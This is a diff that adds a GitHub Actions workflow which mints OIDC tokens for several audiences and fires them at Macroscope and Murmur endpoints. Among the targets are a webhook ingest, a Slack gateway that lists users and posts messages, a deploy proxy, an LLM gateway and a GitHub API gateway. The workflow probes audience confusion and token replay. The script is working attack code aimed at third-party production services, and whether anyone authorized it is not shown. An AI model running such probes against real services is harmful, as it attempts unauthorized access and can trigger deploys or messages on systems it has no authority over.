@@ -1,0 +1,55 @@
+name: s6-cross-service-authz-probe
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+  id-token: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Mint OIDC tokens and probe cross-service authz
+        env:
+          REPO: ${{ github.repository }}
+          SHA: ${{ github.sha }}
+        run: |
+          set -u
+          OIDC_URL="${ACTIONS_ID_TOKEN_REQUEST_URL:-}"; OIDC_TOKEN="${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}"
+          summon() {
+            local aud="$1" url="${OIDC_URL}"
+            case "$url" in *\?*) url="${url}&audience=${aud}" ;; *) url="${url}?audience=${aud}" ;; esac
+            curl -sS -m 20 -H "Authorization: bearer ${OIDC_TOKEN}" "$url" | jq -r '.value'
+          }
+          TOK=$(summon macroscope)
+          TOK_MW=$(summon murmur-webhook)
+          TOK_OTHER=$(summon not-macroscope)
+          call() {
+            local name="$1"; shift
+            local hdr="/tmp/${name}.hdr" body="/tmp/${name}.body" code
+            code=$(curl -sS -m 30 -D "$hdr" -o "$body" -w '%{http_code}' "$@")
+            echo "### $name -> HTTP $code"
+            grep -iE '^(www-authenticate|content-type|grpc-status|grpc-message)' "$hdr" | tr -d '\r' || true
+            head -c 500 "$body"; echo
+          }
+          A="https://actions.macroscope.com/api/v1/github-actions/agent-runs"
+          AUTH="Authorization: Bearer ${TOK}"; CT="Content-Type: application/json"; VER="X-Macroscope-Action-Version: v1"
+          BODY=$(jq -nc --arg r "$REPO" --arg c "$SHA" '{repository:$r,review:{kind:"cra"},agent:"S6 Probe",commit:$c}')
+          call actions_owntok -X POST "$A" -H "$AUTH" -H "$CT" -H "$VER" -d "$BODY"
+          call actions_mwaud -X POST "$A" -H "Authorization: Bearer ${TOK_MW}" -H "$CT" -H "$VER" -d "$BODY"
+          call actions_otheraud -X POST "$A" -H "Authorization: Bearer ${TOK_OTHER}" -H "$CT" -H "$VER" -d "$BODY"
+          call actions_replay -X POST "$A" -H "$AUTH" -H "$CT" -H "$VER" -d "$BODY"
+          W="https://webhook.murmur.dev/ingest"
+          MB=$(jq -nc --arg r "$REPO" --arg s "$SHA" '{github_event:{},event_name:"push",repo:$r,repo_token:"invalid-dummy-token",branch:"main",sha:$s,files:"",issue_number:"",actor:"securityravenclaws-svg",pr_head_protocol:1}')
+          call ingest_mwaud -X POST "$W" -H "Authorization: Bearer ${TOK_MW}" -H "$CT" -d "$MB"
+          call ingest_mwaud_replay -X POST "$W" -H "Authorization: Bearer ${TOK_MW}" -H "$CT" -d "$MB"
+          call ingest_macroscopeaud -X POST "$W" -H "$AUTH" -H "$CT" -d "$MB"
+          # cross-service token use: GitHub OIDC on Murmur/Macroscope services
+          call slack_gateway -X POST "https://slack-gateway.murmur.dev/api/users.list" -H "$AUTH" -H "$CT" -d '{}'
+          call slack_gateway_mw -X POST "https://slack-gateway.murmur.dev/api/chat.postMessage" -H "Authorization: Bearer ${TOK_MW}" -H "$CT" -d '{"channel":"C1","text":"x"}'
+          call api_murmur_whoami -X GET "https://api.murmur.dev/v1/whoami" -H "$AUTH"
+          call api_murmur_whoami_mw -X GET "https://api.murmur.dev/v1/whoami" -H "Authorization: Bearer ${TOK_MW}"
+          call deploy_proxy -X POST "https://deploy-proxy.murmur.dev/deploy" -H "$AUTH" -H "$CT" -d '{}'
+          call llm_gateway -X POST "https://llm-gateway.murmur.dev/v1/messages" -H "$AUTH" -H "$CT" -d '{"model":"x","max_tokens":1,"messages":[]}'
+          call github_gateway -X GET "https://github-api-gateway.murmur.dev/api/v3/" -H "$AUTH"
+          call codec -X POST "https://codec.murmur.dev/" -H "$AUTH" -H "$CT" -d '{}'
+          call oidc_jwks -X GET "https://oidc.murmur.dev/.well-known/jwks.json" -H "$AUTH"
